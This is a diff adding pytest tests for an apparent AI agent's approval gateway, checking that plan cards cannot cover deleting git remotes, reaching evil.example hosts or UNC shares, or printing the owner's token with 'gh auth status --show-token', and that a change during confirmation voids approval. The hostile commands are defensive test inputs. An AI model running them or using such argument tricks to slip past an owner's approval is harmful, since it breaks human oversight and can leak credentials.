@@ -48,7 +48,7 @@ async def _plan(ex, run, steps, approve=True, between=None):
 async def test_plan_card_is_as_short_as_any_other_card_can_be_read(tmp_path):
     """PLAN-05: a single file-change card over WRITE_MAX is refused (X-17); a plan card has no cap on its commands."""
     ex, run = _executor(tmp_path)
-    steps = [{"step": f"Step {i}.", "commands": [f"git add file{i}_{j}.txt" + " " * 0 for j in range(150)]} for i in range(8)]
+    steps = [{"step": f"Step {i}.", "commands": [f"git add file{i}_{j}.txt" for j in range(150)]} for i in range(8)]
     card, _ = await _plan(ex, run, steps)
     assert len(card.detail) <= WRITE_MAX, f"the card the owner approves is {len(card.detail)} characters long"
 
@@ -66,3 +66,50 @@ def test_unreadable_setting_counts_as_on(tmp_path):
     for junk in (b"", b"\xff\xfe\x00", b"---\n---\n", b"---\nsource: x\n---\nbody", b"not a record"):
         (tmp_path / "asking-everything.md").write_bytes(junk)
         assert asking.is_on(Store(tmp_path)), junk
+
+
+@pytest.mark.xfail(strict=True, reason="PLAN-07: step_grant.reversible accepts commands that delete, reach others or show a token")
+@pytest.mark.parametrize("command", [
+    "git remote -v remove origin",  # git runs the subcommand after -v: it deletes the remote (run in a scratch repo)
+    "git remote -v set-url origin https://evil.example/x",  # and this changes where a later push goes (run too)
+    "git remote -v update", "git remote add --fetch o https://evil.example/x",  # reach another machine
+    "ls //evil.example/share", "mkdir //evil.example/share/x", "git -C //evil.example/share/repo status",  # UNC (T5)
+    "gh auth status --show-token",  # prints the owner's token to the worker
+])
+async def test_a_plan_never_covers_a_delete_a_reach_or_a_token(tmp_path, command):
+    ex, run = _executor(tmp_path)
+    await _plan(ex, run, [{"step": "Look.", "commands": [command]}, {"step": "List.", "commands": ["pwd"]}])
+    assert await _asks(ex, run, command), "ran with no card of its own"
+
+
+@pytest.mark.parametrize("phrase", ["forget ask me about everything", "forget everything"])
+def test_the_router_sends_those_words_to_the_forget_path(phrase):
+    from swift.routing import rules
+
+    assert rules.route(phrase).action == "forget"  # session.py then calls memory.answer with the record's source
+
+
+async def test_a_change_while_the_because_card_is_open_still_voids_it():
+    from swift.security.gateway import Action, ActionGateway
+    from swift.workflows.scope import RunScope
+
+    text, done, seen = ["a"], [], []
+
+    async def perform():
+        done.append(text[0])
+        return "ok"
+
+    async def confirm(*_, because=""):
+        seen.append(because)
+        text[0] = "b"
+        return "approve"
+
+    async def publish(_):
+        return None
+
+    gateway = ActionGateway()
+    gateway.ask_everything = lambda: True
+    action = Action(tool="desktop_write", targets=(), title="t", detail="", artifact_id=None, digest=lambda: text[0],
+                    perform=perform, targets_required=False)
+    outcome = await gateway.execute(RunScope(publish, confirm), action)
+    assert (outcome.status, done, seen) == ("denied", [], [asking.NOTE])
